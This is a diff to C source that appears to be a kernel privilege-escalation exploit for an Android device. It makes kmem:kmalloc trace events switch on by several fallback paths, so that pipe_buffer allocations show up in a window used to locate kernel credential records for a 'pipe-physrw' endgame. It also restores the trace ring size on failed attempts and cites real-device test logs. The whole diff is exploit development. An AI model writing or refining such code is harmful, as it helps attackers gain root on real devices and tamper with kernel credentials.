@@ -344,22 +344,89 @@ static unsigned long long u64(const unsigned char *b, size_t o)
     return v;
 }
 
+/* Read an event's enable file: 0 / 1 when readable, -1 when not. */
+static int event_enabled_state(const char *ev)
+{
+    char p[128], v[8];
+    int fd, r = -1;
+
+    snprintf(p, sizeof(p), TR "/events/kmem/%s/enable", ev);
+    fd = open(p, O_RDONLY);
+    if (fd < 0)
+        return -1;
+    memset(v, 0, sizeof(v));
+    if (read(fd, v, sizeof(v) - 1) > 0)
+        r = atoi(v);
+    close(fd);
+    return r;
+}
+
 /* kmem:kmalloc / kmem:kmalloc_node events, owned exclusively by the
  * pipe-physrw endgame window.  The pipe_buffer array is the one allocation
  * the always-on set can never see: its kcalloc() lands in __kmalloc(),
  * which fires kmem:kmalloc -- NOT the kmem:kmem_cache_alloc event the
- * rss_stat triggers arm (the record layouts are byte-identical, so the
- * endgame's size scan works unchanged once the event is on).  Scoped per
- * window on purpose: the default flow must never carry kmalloc records,
- * because a child's plain kmalloc(req 0xb8, alloc 0xc0) would be
- * indistinguishable from a merged cred_jar record and would poison the
- * next run's cred discovery. */
+ * rss_stat triggers arm (the first five 8-byte fields sit at identical
+ * offsets in both records, so the endgame's size scan works unchanged once
+ * the event is on).  Scoped per window on purpose: the default flow must
+ * never carry kmalloc records, because a child's plain kmalloc(req 0xb8,
+ * alloc 0xc0) would be indistinguishable from a merged cred_jar record and
+ * would poison the next run's cred discovery.
+ *
+ * Real-device failure mode (PD2352C, 2026-12-11 log): the per-event enable
+ * write returned an error while every tracing-root write (buffer_size_kb
+ * resize with read-back, tracing_on, trace) succeeded in the same uid and
+ * domain -- on that build the events/ tree is simply not writable, and the
+ * discovery stages only ever *looked* like they armed their events because
+ * the page/cache events were already on.  So the enable now goes through
+ * every path that exists, prefers whichever one verifies, and reports the
+ * exact errno of each failure instead of a bare boolean. */
 static int physrw_kmalloc_events(int on)
 {
-    int rc = wr(TR "/events/kmem/kmalloc/enable", on ? "1" : "0");
+    int r_file, r_set, e_file = 0, e_set = 0, state;
 
+    errno = 0;
+    r_file = wr(TR "/events/kmem/kmalloc/enable", on ? "1" : "0");
+    if (r_file)
+        e_file = errno;
+    /* set_event lives in the tracing root -- the same permission class as
+     * buffer_size_kb.  Writing "kmem:kmalloc" ADDS the event to the enabled
+     * set (leading '!' removes it); other events are untouched. */
+    errno = 0;
+    if (on)
+    {
+        r_set = wr(TR "/set_event", "kmem:kmalloc\n");
+        if (r_set)
+            e_set = errno;
+    }
+    else
+    {
+        wr(TR "/set_event", "!kmem:kmalloc\n");
+        r_set = 0;
+    }
+    /* The rss_stat trigger mechanism the discovery stages use; harmless
+     * when the trigger file is not writable on this build. */
+    wr(TR "/events/kmem/rss_stat/trigger",
+       on ? "enable_event:kmem:kmalloc\n" : "!enable_event:kmem:kmalloc\n");
+    /* GKI 6.1 kmem.h defines no kmalloc_node event at all; a failure here
+     * is expected and never fatal. */
     wr(TR "/events/kmem/kmalloc_node/enable", on ? "1" : "0");
-    return rc;
+
+    if (!on)
+        return 0;
+    state = event_enabled_state("kmalloc");
+    if (state == 1)
+        return 0; /* verified on */
+    if (state < 0 && (!r_file || !r_set))
+    {
+        logf("[+] physrw: kmem:kmalloc enabled (state unreadable, write "
+             "rc file=%d set_event=%d)\n", r_file, r_set);
+        return 0;
+    }
+    logf("[!] physrw: kmem:kmalloc enable failed "
+         "(enable_file rc=%d errno=%d; set_event rc=%d errno=%d; state=%d); "
+         "the array record will not be in the window\n",
+         r_file, e_file, r_set, e_set, state);
+    return -1;
 }
 
 static void enable_events(void)
@@ -1321,6 +1388,11 @@ static void park_exit(int code, const char *why)
      *
      * T28_NO_HOLD=1 restores the old "just exit" behaviour for automation
      * that would rather gamble than sit on a zombie. */
+    /* _exit() skips the atexit handler that restores the trace ring size,
+     * so every failed attempt was leaving 16 MB/CPU pinned (observed as
+     * run 2 of the 2026-12-11 pair reporting orig=16387).  Tracing config
+     * only -- restoring it is safe even while parked on a held zombie. */
+    ring_restore();
     if (g_held && !getenv("T28_NO_HOLD"))
     {
         logf("[!] %s -- holding zombie; reboot before rerun "
@@ -2807,9 +2879,9 @@ static int run_physrw_endgame(unsigned long long cred_va, int go_fd,
      * mismatch, not the window order, is why real-device runs scanned
      * 0 records).  Arm the kmalloc events for this window only. */
     pin(g_cpu);
-    if (physrw_kmalloc_events(1))
-        logf("[!] physrw: kmem:kmalloc enable failed; the array record will "
-             "not be in the window\n");
+    /* physrw_kmalloc_events() logs its own per-path errno detail on
+     * failure; the scan below then reports the 0-record verdict. */
+    (void)physrw_kmalloc_events(1);
     trace_start();
     if (pipe(pfd))
     {
